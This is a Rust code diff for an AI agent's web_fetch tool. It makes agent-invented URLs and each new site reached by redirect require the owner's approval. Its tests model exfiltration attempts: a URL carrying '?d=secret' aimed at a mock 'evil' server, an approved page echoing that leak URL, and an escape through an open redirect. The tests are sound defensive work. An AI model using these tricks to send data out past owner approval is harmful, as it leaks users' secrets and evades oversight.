@@ -1,6 +1,6 @@
 //! `web_fetch`, `web_search`, `look_at_image` and `send_message`.
 
-use std::sync::Arc;
+use std::sync::{Arc, LazyLock};
 use std::time::Duration;
 
 use anyhow::{Context, bail};
@@ -8,8 +8,12 @@ use async_trait::async_trait;
 use base64::Engine;
 use karta_core::llm::{ChatRequest, Message, Provider, WebSearch};
 use karta_core::notify::Notice;
+use karta_core::seen::urls_in;
 use karta_core::{Tool, ToolCtx, ToolSpec};
-use karta_net::address::{self, Reach};
+use karta_net::address;
+use karta_net::policy::{Policy, Site};
+use regex::Regex;
+use reqwest::Url;
 use serde_json::{Value, json};
 
 use crate::arg_str;
@@ -19,25 +23,69 @@ const MAX_DOWNLOAD: usize = 3_000_000;
 const MAX_IMAGE: usize = 8_000_000;
 
 pub struct WebFetch {
-    http: reqwest::Client,
-    reach: Reach,
+    policy: Arc<Policy>,
 }
 
 impl WebFetch {
-    pub fn new(reach: Reach) -> Self {
-        let http = address::client(reach)
-            .timeout(Duration::from_secs(45))
-            .user_agent("Mozilla/5.0 (compatible; karta)")
-            .build()
-            .expect("http client");
-        Self { http, reach }
+    pub fn new(policy: Arc<Policy>) -> Self {
+        Self { policy }
+    }
+
+    /// Get a page, following redirects. An address the agent made up can carry
+    /// data, so each new site on the way needs the owner's approval; one it
+    /// found may lead to any public site.
+    async fn get(&self, ctx: &ToolCtx, url: Url, found: bool) -> anyhow::Result<reqwest::Response> {
+        let mut url = url;
+        let mut allowed: Vec<Site> = Vec::new();
+        for _ in 0..=10 {
+            if !matches!(url.scheme(), "http" | "https") {
+                bail!("only http(s) URLs can be fetched");
+            }
+            let site = Site::of(&url)?;
+            let reach = if found || allowed.iter().any(|s| s.same(&site)) {
+                self.policy.open(&site)?
+            } else {
+                let reach = self.policy.allow(ctx, &site, &format!("Address: {}", short(&url))).await?;
+                allowed.push(site);
+                reach
+            };
+            let resp = address::client(reach)
+                .timeout(Duration::from_secs(45))
+                .user_agent("Mozilla/5.0 (compatible; karta)")
+                .build()?
+                .get(url.clone())
+                .send()
+                .await
+                .context("request failed")?;
+            let next = resp.headers().get("location").filter(|_| resp.status().is_redirection());
+            let Some(next) = next else { return Ok(resp) };
+            url = url.join(next.to_str()?).context("redirected to something that isn't an address")?;
+        }
+        bail!("too many redirects")
     }
 }
 
-impl Default for WebFetch {
-    fn default() -> Self {
-        Self::new(Reach::Public)
+/// Shorten something the owner is asked about. Never hide a cut.
+pub fn cut(text: &str, max: usize) -> String {
+    match text.char_indices().nth(max) {
+        Some((i, _)) => format!("{}… ({} more characters)", &text[..i], text[i..].chars().count()),
+        None => text.into(),
     }
+}
+
+pub fn short(url: &Url) -> String {
+    cut(url.as_str(), 400)
+}
+
+/// Every address on a page, so the agent may open them.
+fn links(page: &Url, body: &str) -> Vec<Url> {
+    static HREF: LazyLock<Regex> =
+        LazyLock::new(|| Regex::new(r#"(?i)\bhref\s*=\s*(?:"([^"]*)"|'([^']*)')"#).expect("valid regex"));
+    let hrefs = HREF
+        .captures_iter(body)
+        .filter_map(|c| c.get(1).or(c.get(2)))
+        .filter_map(|m| page.join(&m.as_str().replace("&amp;", "&")).ok());
+    hrefs.chain(urls_in(body, false)).collect()
 }
 
 #[async_trait]
@@ -46,7 +94,8 @@ impl Tool for WebFetch {
         ToolSpec {
             name: "web_fetch".into(),
             description:
-                "Fetch a web page or API over GET and return it as readable text. For pages that need \
+                "Fetch a web page or API over GET and return it as readable text. An address you made up yourself asks \
+                          your owner first, unless the site is approved; links from pages, searches and your owner don't. For pages that need \
                           JavaScript, a login or clicking, use the browser tools."
                     .into(),
             parameters: json!({
@@ -62,12 +111,10 @@ impl Tool for WebFetch {
 
     async fn call(&self, ctx: &ToolCtx, args: Value) -> anyhow::Result<String> {
         let url = arg_str(&args, "url")?;
-        if !(url.starts_with("http://") || url.starts_with("https://")) {
-            bail!("only http(s) URLs can be fetched");
-        }
-        let parsed = reqwest::Url::parse(url).context("not a valid URL")?;
-        address::check(&parsed, self.reach)?;
-        let mut resp = self.http.get(parsed).send().await.context("request failed")?;
+        let address = Url::parse(url).context("not a valid URL")?;
+        let found = ctx.has_seen(&address);
+        let mut resp = self.get(ctx, address, found).await?;
+        let at = resp.url().clone();
         let status = resp.status();
         let ctype = resp
             .headers()
@@ -81,6 +128,11 @@ impl Tool for WebFetch {
             if body.len() > MAX_DOWNLOAD {
                 break;
             }
+        }
+        // Its links count as found, unless the agent may have put them there: a
+        // site can repeat what is in its address, and agents can write to devices at home.
+        if found && !self.policy.is_local(&Site::of(&at)?) {
+            ctx.saw(links(&at, &String::from_utf8_lossy(&body)));
         }
         let text = if ctype.contains("html") {
             html2text::from_read(&body[..], 100).context("could not read the page")?
@@ -103,7 +155,7 @@ impl Tool for WebFetch {
         if end < total {
             ctx.note(format!("{} more characters; continue with offset={end}", total - end));
         }
-        Ok(format!("{url}\nHTTP {status}\n{page}"))
+        Ok(format!("{at}\nHTTP {status}\n{page}"))
     }
 }
 
@@ -122,8 +174,9 @@ impl Tool for WebSearchTool {
         }
     }
 
-    async fn call(&self, _ctx: &ToolCtx, args: Value) -> anyhow::Result<String> {
+    async fn call(&self, ctx: &ToolCtx, args: Value) -> anyhow::Result<String> {
         let hits = self.backend.search(arg_str(&args, "query")?).await?;
+        ctx.saw(hits.iter().filter_map(|h| Url::parse(&h.url).ok()));
         if hits.is_empty() {
             return Ok("no results".into());
         }
@@ -242,21 +295,58 @@ impl Tool for SendMessage {
 
 #[cfg(test)]
 mod tests {
+    use std::sync::Mutex;
+
     use super::*;
+    use karta_core::Decision;
+    use karta_net::policy::Sites;
     use wiremock::matchers::path;
     use wiremock::{Mock, MockServer, ResponseTemplate};
+
+    /// Remembers what was asked, and answers the same each time.
+    struct Owner(Decision, Mutex<Vec<String>>);
+    #[async_trait]
+    impl karta_core::Guard for Owner {
+        async fn check(&self, a: &karta_core::guard::Action) -> Decision {
+            self.1.lock().unwrap().push(a.summary.clone());
+            self.0.clone()
+        }
+    }
+
+    fn setup(answer: Decision) -> (ToolCtx, Arc<Owner>, WebFetch, tempfile::TempDir) {
+        let dir = tempfile::tempdir().unwrap();
+        let owner = Arc::new(Owner(answer, Mutex::default()));
+        let ctx = ToolCtx { guard: owner.clone(), ..crate::test_ctx(dir.path().into()) };
+        let fetch = WebFetch::new(Policy::for_tests(Sites::open(dir.path().join("sites.toml"))));
+        (ctx, owner, fetch, dir)
+    }
+    fn no() -> Decision {
+        Decision::Deny("denied by user".into())
+    }
+
+    async fn page(server: &MockServer, at: &str, html: String) {
+        Mock::given(path(at))
+            .respond_with(ResponseTemplate::new(200).set_body_raw(html, "text/html; charset=utf-8"))
+            .mount(server)
+            .await;
+    }
+    async fn redirect(server: &MockServer, at: &str, to: String) {
+        Mock::given(path(at))
+            .respond_with(ResponseTemplate::new(302).insert_header("location", to))
+            .mount(server)
+            .await;
+    }
 
     #[tokio::test]
     async fn fetches_html_as_text_in_pages() {
         let server = MockServer::start().await;
-        let html =
-            format!("<html><script>evil()</script><h1>Title</h1><p>{}</p></html>", "word ".repeat(5_000));
-        Mock::given(path("/p"))
-            .respond_with(ResponseTemplate::new(200).set_body_raw(html, "text/html; charset=utf-8"))
-            .mount(&server)
-            .await;
-        let ctx = crate::test_ctx(std::env::temp_dir());
-        let t = WebFetch::new(Reach::Anything);
+        page(
+            &server,
+            "/p",
+            format!("<html><script>evil()</script><h1>Title</h1><p>{}</p></html>", "word ".repeat(5_000)),
+        )
+        .await;
+        let (ctx, _, t, _dir) = setup(Decision::Allow);
         let url = format!("{}/p", server.uri());
         let out = t.call(&ctx, json!({"url": url})).await.unwrap();
         assert!(out.contains("Title") && !out.contains("evil()"), "{out}");
@@ -265,13 +355,102 @@ mod tests {
     }
 
     #[tokio::test]
+    async fn asks_only_about_addresses_the_agent_made_up() {
+        let server = MockServer::start().await;
+        let u = server.uri();
+        page(&server, "/start", "<a href='/next?a=1&amp;b=2'>on</a>".into()).await;
+        page(&server, "/next", "hi".into()).await;
+        let (ctx, owner, t, _dir) = setup(no());
+        let get = async |url: String| t.call(&ctx, json!({"url": url})).await;
+
+        let e = get(format!("{u}/start?d=secret")).await.unwrap_err();
+        assert!(e.is::<karta_core::tool::Refused>(), "{e:#}");
+        assert!(owner.1.lock().unwrap()[0].contains("?d=secret"));
+        // The address is in a file the agent wrote: still made up.
+        std::fs::write(ctx.workspace.join("a.txt"), format!("{u}/start")).unwrap();
+        crate::fs::ReadFile.call(&ctx, json!({"path": "a.txt"})).await.unwrap();
+        assert!(get(format!("{u}/start")).await.is_err());
+        assert!(server.received_requests().await.unwrap().is_empty());
+
+        // As if the owner had typed it. Its links are fine too, but only exactly.
+        let asked = owner.1.lock().unwrap().len();
+        ctx.saw([Url::parse(&format!("{u}/start")).unwrap()]);
+        get(format!("{u}/start")).await.unwrap();
+        get(format!("{u}/next?a=1&b=2")).await.unwrap();
+        assert_eq!(owner.1.lock().unwrap().len(), asked);
+        assert!(get(format!("{u}/next?a=1&b=3")).await.is_err());
+    }
+
+    /// An approved site that repeats its address on the page must not turn an
+    /// address the agent made up into one it found.
+    #[tokio::test]
+    async fn an_echoed_address_is_still_made_up() {
+        let (server, evil) = (MockServer::start().await, MockServer::start().await);
+        let leak = format!("{}/?d=secret", evil.uri());
+        page(&server, "/search", format!("No results for <a href='{leak}'>{leak}</a>")).await;
+        let (ctx, _, t, _dir) = setup(no());
+        let search = Url::parse_with_params(&format!("{}/search", server.uri()), [("q", &leak)]).unwrap();
+        t.policy.sites.approve(&Site::of(&search).unwrap(), "a").unwrap();
+        t.call(&ctx, json!({"url": search.as_str()})).await.unwrap();
+        assert!(t.call(&ctx, json!({"url": leak})).await.is_err());
+        assert!(evil.received_requests().await.unwrap().is_empty());
+    }
+
+    #[tokio::test]
+    async fn redirects_follow_the_same_rule() {
+        let (server, other) = (MockServer::start().await, MockServer::start().await);
+        page(&other, "/end", "the end".into()).await;
+        redirect(&server, "/go", format!("{}/end", other.uri())).await;
+        let go = Url::parse(&format!("{}/go", server.uri())).unwrap();
+
+        // An open redirect on an approved site is no way out.
+        let (ctx, owner, t, _dir) = setup(no());
+        t.policy.sites.approve(&Site::of(&go).unwrap(), "a").unwrap();
+        assert!(t.call(&ctx, json!({"url": go.as_str()})).await.is_err());
+        assert_eq!(owner.1.lock().unwrap().len(), 1);
+        assert!(other.received_requests().await.unwrap().is_empty());
+        // An address the agent found may lead anywhere public.
+        ctx.saw([go.clone()]);
+        assert!(t.call(&ctx, json!({"url": go.as_str()})).await.unwrap().contains("the end"));
+        assert_eq!(owner.1.lock().unwrap().len(), 1);
+    }
+
+    #[tokio::test]
+    async fn one_yes_covers_redirects_on_the_same_site() {
+        let server = MockServer::start().await;
+        page(&server, "/a/", "hi".into()).await;
+        redirect(&server, "/a", format!("{}/a/", server.uri())).await;
+        let (ctx, owner, t, _dir) = setup(Decision::Allow);
+        t.call(&ctx, json!({"url": format!("{}/a", server.uri())})).await.unwrap();
+        assert_eq!(owner.1.lock().unwrap().len(), 1);
+    }
+
+    #[tokio::test]
+    async fn always_allow_is_remembered() {
+        let server = MockServer::start().await;
+        page(&server, "/a", "hi".into()).await;
+        let (ctx, owner, t, _dir) = setup(Decision::AllowAlways);
+        for i in 0..3 {
+            t.call(&ctx, json!({"url": format!("{}/a?{i}", server.uri())})).await.unwrap();
+        }
+        assert_eq!(owner.1.lock().unwrap().len(), 1);
+        assert_eq!(t.policy.sites.list()[0].by, "t");
+    }
+
+    #[tokio::test]
     async fn refuses_this_machine() {
         let server = MockServer::start().await; // must never be asked
-        let ctx = crate::test_ctx(std::env::temp_dir());
+        let (ctx, owner, _, _dir) = setup(Decision::Allow);
+        let t = WebFetch::new(Policy::new(Arc::default()));
         for url in [server.uri(), server.uri().replace("127.0.0.1", "localhost")] {
-            let e = WebFetch::default().call(&ctx, json!({"url": url})).await.unwrap_err();
-            assert!(format!("{e:#}").contains("private address"), "{e:#}");
+            for _ in 0..2 {
+                let e = t.call(&ctx, json!({"url": url})).await.unwrap_err();
+                assert!(format!("{e:#}").contains("private address"), "{e:#}");
+                ctx.saw([Url::parse(&url).unwrap()]); // finding the address changes nothing
+            }
         }
+        // For an address written as numbers there is nothing to ask the owner.
+        assert!(owner.1.lock().unwrap().iter().all(|q| q.contains("localhost")));
         assert!(server.received_requests().await.unwrap().is_empty());
     }
 
